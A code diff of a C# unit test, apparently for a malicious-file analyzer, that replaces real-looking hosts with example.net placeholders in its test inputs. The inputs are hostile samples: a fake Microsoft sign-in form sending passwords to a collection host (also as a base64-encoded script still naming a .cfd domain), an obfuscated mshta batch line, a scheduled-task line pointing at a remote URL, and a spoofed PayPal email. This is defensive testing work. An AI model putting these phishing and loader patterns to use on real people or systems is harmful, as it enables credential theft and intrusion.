@@ -258,13 +258,13 @@ public sealed class AnalysisGapTests
     /// An analyst sees the rules and the other reasons as the explanation of the verdict, so nothing else may count.
     /// </summary>
     [Theory]
-    [InlineData("a.html", "<!doctype html><title>Microsoft - Sign in</title><form action='https://collect.sign-in.cfd/p'><input type=password></form>")]
+    [InlineData("a.html", "<!doctype html><title>Microsoft - Sign in</title><form action='https://collect.sign-in.example.net/p'><input type=password></form>")]
     [InlineData("a.html", "<!doctype html><script>document.write(atob('PGZvcm0gYWN0aW9uPSJodHRwczovL2NvbGxlY3Quc2lnbi1pbi5jZmQvcCI+PGlucHV0IHR5cGU9cGFzc3dvcmQ+PC9mb3JtPg=='))</script>")]
     [InlineData("a.doc", "{\\rtf1 {\\object{\\*\\objdata 0105{\\*\\x 00}00}}}")]
     [InlineData("a.bat", "@echo off\r\nset a=msh\r\n%a%ta.exe b\r\n")]
     [InlineData("a.txt", "<html><script>var a = 1;</script></html>")]
     [InlineData("a.vbe", "#@~^AAAA==abc^#~@")]
-    [InlineData("a.ps1", "schtasks /create https://files.sign-in.cfd/a")]
+    [InlineData("a.ps1", "schtasks /create https://files.sign-in.example.net/a")]
     [InlineData("a.eml", "From: \"PayPal\" <a@b.example>\nTo: c@d.example\nSubject: x\nAuthentication-Results: dmarc=fail\n\nHello")]
     [InlineData("a.zip", "")]
     public void EveryPointOfTheRisk_IsExplained(string name, string content)
